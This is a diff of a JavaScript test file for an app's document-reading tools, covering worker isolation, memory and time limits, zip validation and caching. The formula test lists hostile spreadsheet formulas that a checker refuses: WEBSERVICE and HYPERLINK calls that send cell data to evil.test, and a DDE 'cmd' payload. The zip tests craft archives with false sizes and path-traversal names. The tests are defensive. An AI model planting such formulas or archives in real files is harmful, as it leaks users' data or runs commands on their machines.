@@ -10,11 +10,22 @@ const path = require('node:path');
 
 const VENDOR = path.join(__dirname, '..', 'lib', 'vendor', 'documents.cjs');
 
-test('the document libraries load on the first call that needs them, not with the tools', () => {
+test('the document libraries load on the first call that needs them, and reading never loads them here', async (t) => {
   const { createDocumentTools } = require('../lib/document-tools.cjs');
   const tools = createDocumentTools({ getWorkspace: () => ({ current: () => ({ name: 'x', path: '/x' }) }), renderPdf: async () => Buffer.from('') });
   assert.equal(tools.definitions().length, 6);
   assert.equal(require.cache[VENDOR], undefined, 'lib/vendor/documents.cjs is not loaded yet');
+  // document_read parses in a worker thread: the libraries never load in this process.
+  const { createWorkspace } = require('../lib/workspace.cjs');
+  const root = fs.realpathSync.native(fs.mkdtempSync(path.join(os.tmpdir(), 'sm-docs-lazy-')));
+  const workspace = createWorkspace({ approve: async () => true });
+  t.after(() => { workspace.dispose(); fs.rmSync(root, { recursive: true, force: true }); });
+  await workspace.select(root);
+  fs.writeFileSync(path.join(root, 'a.pdf'), makePdf(['Read in a worker']));
+  const reader = createDocumentTools({ getWorkspace: () => workspace });
+  const text = (await reader.call('read', { path: 'a.pdf' })).text;
+  assert.match(text, /Read in a worker/);
+  assert.equal(require.cache[VENDOR], undefined, 'still not loaded in the main process');
 });
 
 const { createWorkspace, BINARY_LIMIT } = require('../lib/workspace.cjs');
@@ -328,7 +339,14 @@ test('an Excel workbook keeps types, formulas as text, formats and the header; s
 test('formulas that reach outside the workbook are refused; cells are checked', () => {
   assert.equal(checkFormula('=SUM(A1:A3)', 'f'), 'SUM(A1:A3)');
   assert.equal(checkFormula('CONCAT("a|b", "[x]")', 'f'), 'CONCAT("a|b", "[x]")', 'inside quotes is fine');
-  for (const formula of ['WEBSERVICE("https://evil.test/?"&A1)', 'cmd|\' /C calc\'!A0', "'[other.xlsx]Sheet1'!A1", 'RTD("x",,"y")', 'importxml("https://x","//a")', '[1]Sheet1!A1']) {
+  // Table references and a link to a fixed address are fine.
+  for (const formula of ['SUM(Table1[Amount])', 'Table1[[#Headers],[Col]]', 'HYPERLINK("https://example.test/report", "Report")', 'HYPERLINK("https://x.test", A1&" link")']) {
+    assert.equal(checkFormula(formula, 'f'), formula, formula);
+  }
+  for (const formula of ['WEBSERVICE("https://evil.test/?"&A1)', 'cmd|\' /C calc\'!A0', "'[other.xlsx]Sheet1'!A1", 'RTD("x",,"y")', 'importxml("https://x","//a")', '[1]Sheet1!A1',
+    "'https://evil.test/[a.xlsx]S'!A1", 'SUM([Book2.xlsx]Sheet1!A1:A3)',
+    // A link whose address is built from the workbook's data sends that data when it is clicked.
+    'HYPERLINK("https://evil.test/?q="&A1)', 'HYPERLINK(A1)', 'hyperlink(CONCAT("https://evil.test/", B2), "go")', 'IF(A1, HYPERLINK(B1))']) {
     assert.throws(() => checkFormula(formula, 'f'), /outside the workbook/, formula);
   }
   assert.throws(() => checkCell({ date: '2026-02-30' }, 'c'), /real date/);
@@ -548,4 +566,152 @@ test('the four built-in document skills load, and every tool they name exists', 
     assert.match(body, /document_read/, name);
     for (const [tool] of body.matchAll(/\bdocument_[a-z_]+/g)) assert.ok(names.has(tool), `${name} names ${tool}`);
   }
+});
+
+const { createWorkerRunner, createUtilityRunner } = require('../lib/documents/isolate.cjs');
+const { checkZip } = require('../lib/documents/zip.cjs');
+const { vendor } = require('../lib/documents/vendor.cjs');
+const { cleanMessage } = require('../lib/documents/common.cjs');
+const { createTextCache } = require('../lib/document-tools.cjs');
+
+test('a file that needs more memory than allowed ends its worker with a tool error, and this process carries on', async (t) => {
+  const { root, workspace } = await setup(t);
+  const { JSZip } = require(VENDOR);
+  // An honest docx whose 20 MB of XML becomes far more than 64 MB of objects when parsed.
+  const zip = new JSZip();
+  zip.file('[Content_Types].xml', '<?xml version="1.0"?><Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types"><Default Extension="xml" ContentType="application/xml"/></Types>');
+  zip.file('word/document.xml', `<?xml version="1.0"?><w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main"><w:body>${'<w:p><w:r><w:t>x</w:t></w:r></w:p>'.repeat(600_000)}</w:body></w:document>`);
+  fs.writeFileSync(path.join(root, 'huge.docx'), await zip.generateAsync({ type: 'nodebuffer', compression: 'DEFLATE' }));
+  const tools = createDocumentTools({ getWorkspace: () => workspace, runParse: createWorkerRunner({ heapMb: 64, timeoutMs: 60_000 }), textCache: createTextCache() });
+  await assert.rejects(tools.call('read', { path: 'huge.docx' }), (error) => {
+    assert.equal(error.name, 'DocumentError');
+    assert.match(error.message, /more memory than ScaleMax allows/);
+    return true;
+  });
+  // Still here, and the next file reads.
+  fs.writeFileSync(path.join(root, 'ok.pdf'), makePdf(['After the big one']));
+  assert.match((await tools.call('read', { path: 'ok.pdf' })).text, /After the big one/);
+});
+
+test('a parse that never answers is stopped at the time limit', async () => {
+  const run = createWorkerRunner({ timeoutMs: 400, childPath: path.join(__dirname, 'fixtures', 'hang-child.cjs') });
+  const started = Date.now();
+  await assert.rejects(run({ op: 'read', bytes: Buffer.from('x'), extension: '.pdf' }), /took longer than/);
+  assert.ok(Date.now() - started < 5000);
+});
+
+test('the utility-process runner: the job once spawned, the answer, a kill, and an exit without answer as an error', async () => {
+  const { EventEmitter } = require('node:events');
+  const { handle } = require('../lib/documents/parse-child.cjs');
+  const forks = [];
+  const utilityProcess = {
+    fork(file, args, options) {
+      const child = new EventEmitter();
+      child.killed = false;
+      child.kill = () => { child.killed = true; return true; };
+      child.postMessage = (job) => { child.job = job; if (child.answer) void handle(job).then((answer) => child.emit('message', answer)); else child.emit('exit', 134); };
+      forks.push({ file, args, options, child });
+      setImmediate(() => child.emit('spawn'));
+      return child;
+    },
+  };
+  const run = createUtilityRunner({ utilityProcess, heapMb: 256 });
+  const first = run({ op: 'read', bytes: makePdf(['From a helper']), extension: '.pdf', options: {} });
+  forks[0].child.answer = true;
+  const result = await first;
+  assert.match(result.text, /From a helper/);
+  assert.equal(forks[0].child.killed, true, 'stopped after its answer');
+  assert.ok(forks[0].child.job.bytes instanceof Uint8Array);
+  assert.deepEqual(forks[0].options.execArgv, ['--max-old-space-size=256']);
+  assert.match(forks[0].file, /parse-child\.cjs$/);
+  await assert.rejects(run({ op: 'read', bytes: Buffer.from('x'), extension: '.pdf' }), /more memory/);
+});
+
+test('a zip part that unpacks to more than it declares is refused before any library sees it', async (t) => {
+  const { JSZip } = require(VENDOR);
+  const zip = new JSZip();
+  zip.file('ppt/slides/slide1.xml', `<p:sld><a:p><a:t>${'a'.repeat(2_000_000)}</a:t></a:p></p:sld>`);
+  const bytes = await zip.generateAsync({ type: 'nodebuffer', compression: 'DEFLATE' });
+  // Say 1000 bytes, in the central directory and in the local header.
+  const central = bytes.lastIndexOf(Buffer.from([0x50, 0x4b, 0x01, 0x02]));
+  bytes.writeUInt32LE(1000, central + 24);
+  bytes.writeUInt32LE(1000, 22);
+  assert.throws(() => checkZip(bytes), /another size than it declares/);
+  const { root, workspace } = await setup(t);
+  fs.writeFileSync(path.join(root, 'liar.pptx'), bytes);
+  const tools = createDocumentTools({ getWorkspace: () => workspace, textCache: createTextCache() });
+  await assert.rejects(tools.call('read', { path: 'liar.pptx' }), /another size than it declares/);
+  fs.writeFileSync(path.join(root, 'liar.xlsx'), bytes);
+  await assert.rejects(tools.call('update_xlsx', { path: 'liar.xlsx', updates: [{ sheet: 'A', cell: 'A1', value: 1 }] }), /another size than it declares/);
+  // Unsafe names, and more unpacked than allowed in all.
+  for (const name of ['../evil.xml', '/abs.xml', 'a\\b.xml']) {
+    // Made under a harmless name of the same length, then renamed in both headers.
+    const placeholder = 'q'.repeat(name.length);
+    const bad = new JSZip();
+    bad.file(placeholder, 'x');
+    const made = await bad.generateAsync({ type: 'nodebuffer' });
+    let at = made.indexOf(placeholder);
+    while (at !== -1) { made.write(name, at, 'latin1'); at = made.indexOf(placeholder, at + 1); }
+    assert.throws(() => checkZip(made), /unsafe name/, name);
+  }
+  const many = new JSZip();
+  for (let index = 0; index < 3; index += 1) many.file(`p${index}.xml`, 'b'.repeat(1000));
+  const small = await many.generateAsync({ type: 'nodebuffer', compression: 'DEFLATE' });
+  assert.throws(() => checkZip(small, { ...LIMITS, zipTotalBytes: 2500 }), /unpacks to more than/);
+  assert.equal(checkZip(small).length, 3);
+});
+
+test('library errors reach the model without paths', () => {
+  assert.throws(() => vendor(path.join(os.tmpdir(), 'no-such-dir', 'documents.cjs')), (error) => {
+    assert.equal(error.name, 'DocumentError');
+    assert.doesNotMatch(error.message, /no-such-dir|Require stack|\//);
+    return true;
+  });
+  assert.equal(cleanMessage("Cannot find module '/Users/me/app.asar/lib/x.cjs'\nRequire stack:\n- /Users/me/main.js"), "Cannot find module '<path>'");
+  assert.equal(cleanMessage('bad entry in C:\\Users\\me\\file.xml at 1/2'), 'bad entry in <path> at 1/2');
+});
+
+test('a binary file keeps only its earlier version, so three large replacements can all be undone', async (t) => {
+  const store = fs.realpathSync.native(fs.mkdtempSync(path.join(os.tmpdir(), 'sm-docs-budget-')));
+  t.after(() => fs.rmSync(store, { recursive: true, force: true }));
+  const checkpoints = createCheckpoints({ dir: store, limits: { maxBytes: 100 } });
+  const recorder = checkpoints.recorder({ requestId: 'budget', folder: { path: store, name: 'x' } });
+  const crypto = require('node:crypto');
+  const sha = (bytes) => crypto.createHash('sha256').update(bytes).digest('hex');
+  for (const name of ['a.pdf', 'b.pdf', 'c.pdf']) {
+    const before = Buffer.alloc(30, 1);
+    const after = Buffer.alloc(30, 2);
+    recorder.record({ path: name, binary: true, before, beforeRevision: sha(before), after, afterRevision: sha(after) });
+  }
+  assert.deepEqual(recorder.summary().files.map((file) => [file.path, Boolean(file.untracked)]), [['a.pdf', false], ['b.pdf', false], ['c.pdf', false]]);
+  assert.deepEqual(fs.readdirSync(path.join(store, 'budget')).filter((name) => name.endsWith('.after')), []);
+});
+
+test('paging through a file parses it once (text cached by revision)', async (t) => {
+  const { root, workspace } = await setup(t);
+  let runs = 0;
+  const worker = createWorkerRunner();
+  const tools = createDocumentTools({ getWorkspace: () => workspace, runParse: (job) => { runs += 1; return worker(job); }, textCache: createTextCache() });
+  fs.writeFileSync(path.join(root, 'long.pdf'), makePdf(Array.from({ length: 30 }, (_, index) => `Page text number ${index} ${'z'.repeat(80)}`)));
+  const first = (await tools.call('read', { path: 'long.pdf', max_chars: 1000 })).text;
+  const start = Number(/start (\d+)\]/.exec(first)[1]);
+  const second = (await tools.call('read', { path: 'long.pdf', start, max_chars: 1000 })).text;
+  assert.match(second, /characters 1001-2000/);
+  assert.equal(runs, 1);
+  // A changed file is a new revision: parsed again.
+  fs.writeFileSync(path.join(root, 'long.pdf'), makePdf(['Changed']));
+  assert.match((await tools.call('read', { path: 'long.pdf' })).text, /Changed/);
+  assert.equal(runs, 2);
+  // The cache is bounded.
+  const cache = createTextCache({ maxChars: 10 });
+  cache.set('a', { text: '123456' });
+  cache.set('b', { text: '123456' });
+  assert.equal(cache.get('a'), null);
+  assert.equal(cache.get('b').text, '123456');
+  let clock = 0;
+  const old = createTextCache({ ttlMs: 5, now: () => clock });
+  old.set('k', { text: 'x' });
+  assert.equal(old.get('k').text, 'x');
+  clock = 10;
+  assert.equal(old.get('k'), null, 'gone after its time');
 });
